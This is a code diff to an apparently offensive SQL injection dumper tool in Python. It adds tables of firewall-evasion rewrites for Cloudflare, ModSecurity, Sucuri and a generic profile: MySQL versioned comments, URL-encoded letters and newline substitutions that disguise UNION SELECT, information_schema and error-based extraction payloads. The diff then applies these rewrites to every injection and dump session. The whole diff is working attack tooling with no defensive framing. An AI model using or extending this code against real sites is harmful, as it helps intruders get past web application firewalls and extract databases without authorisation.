@@ -231,6 +231,7 @@ class SQLiDumper:
         self.max_rows = max_rows
         self.timeout = timeout
         self.blind_enabled = blind_enabled
+        self._waf_evasion = ""  # v7.0 Step 4: Set per-dump from sqli.waf_evasion
         
         # Initialize blind dumper
         self.blind_dumper = BlindDumper(
@@ -382,7 +383,11 @@ class SQLiDumper:
         If is_replace, the query already includes a prefix that replaces
         the original value (numeric styles like -1). Otherwise, append
         the injection after the original value.
+        
+        v7.0 Step 4: Applies WAF evasion to query before injection.
         """
+        # v7.0: Apply WAF evasion to SQL query keywords
+        query = self._apply_waf_evasion(query)
         if is_replace:
             return query
         return f"{original}{query}"
@@ -392,6 +397,67 @@ class SQLiDumper:
         if suffix and not suffix.startswith(" "):
             return f" {suffix}"
         return suffix
+
+    # v7.0 Step 4: WAF evasion transformations for extraction queries
+    # Same replacement tables as union_dumper + blind_dumper for consistency
+    _WAF_EVASION_REPLACEMENTS = {
+        "generic": {
+            "UNION SELECT": "UNION/*!50000SELECT*/",
+            "UNION ALL SELECT": "UNION/*!50000ALL*//*!50000SELECT*/",
+            "GROUP_CONCAT": "GROUP_CONCAT/*!*/",
+            "CONCAT(": "CONCAT/*!*/(",
+            "EXTRACTVALUE(": "EXTRACTVALUE/*!*/(",
+            "UPDATEXML(": "UPDATEXML/*!*/(",
+            "information_schema.": "/*!50000information_schema*/.",
+            "FROM ": "/*!50000FROM*/ ",
+            "WHERE ": "/*!50000WHERE*/ ",
+            "LIMIT ": "/*!50000LIMIT*/ ",
+            "ORDER BY": "/*!50000ORDER*/ BY",
+            " AND ": " /*!50000AND*/ ",
+        },
+        "cloudflare": {
+            "UNION SELECT": "/*!50000%55nion*/ /*!50000%53elect*/",
+            "UNION ALL SELECT": "/*!50000%55nion*/ ALL /*!50000%53elect*/",
+            "GROUP_CONCAT": "GROUP_CONCAT/*!*/",
+            "EXTRACTVALUE(": "EXTRACTVALUE/*!*/(",
+            "information_schema.": "/*!50000information_schema*/.",
+            "FROM ": "/*!50000FROM*/ ",
+            "WHERE ": "/*!50000WHERE*/ ",
+        },
+        "modsecurity": {
+            "UNION SELECT": "UNION%0aSELECT",
+            "UNION ALL SELECT": "UNION%0aALL%0aSELECT",
+            "GROUP_CONCAT": "GROUP_CONCAT",
+            "information_schema.": "information_schema%0a.",
+            "FROM ": "FROM%0a",
+            "WHERE ": "WHERE%0a",
+        },
+        "sucuri": {
+            "UNION SELECT": "UNION+ALL+SELECT",
+            "UNION ALL SELECT": "UNION+ALL+SELECT",
+            "information_schema.": "information_schema/**_**/.",
+        },
+    }
+
+    def _apply_waf_evasion(self, payload: str) -> str:
+        """Apply WAF-specific evasion to SQL payload keywords.
+        
+        v7.0 Step 4: Thread WAF evasion from scanner through all dumper paths.
+        """
+        if not self._waf_evasion:
+            return payload
+        
+        waf = self._waf_evasion.lower()
+        
+        # Try WAF-specific rules first, then fall back to generic
+        rules = self._WAF_EVASION_REPLACEMENTS.get(waf, {})
+        if not rules:
+            rules = self._WAF_EVASION_REPLACEMENTS.get("generic", {})
+        
+        for original, replacement in rules.items():
+            payload = payload.replace(original, replacement)
+        
+        return payload
 
     async def _error_extract(self, sqli: SQLiResult, session: aiohttp.ClientSession,
                               subquery: str) -> Optional[str]:
@@ -464,6 +530,8 @@ class SQLiDumper:
             )
         
         for injection in injections:
+            # v7.0 Step 4: Apply WAF evasion to error-based injection strings
+            injection = self._apply_waf_evasion(injection)
             test_params = params.copy()
             test_params[sqli.parameter] = [str(original) + injection]
             test_url = scanner._build_url(base, test_params)
@@ -1687,6 +1755,9 @@ class SQLiDumper:
             dbms=sqli.dbms or "unknown",
             database=sqli.current_db or "",
         )
+        
+        # v7.0 Step 4: Set WAF evasion for this dump session
+        self._waf_evasion = getattr(sqli, 'waf_evasion', '') or ''
         
         import time as _time
         _dump_start = _time.monotonic()
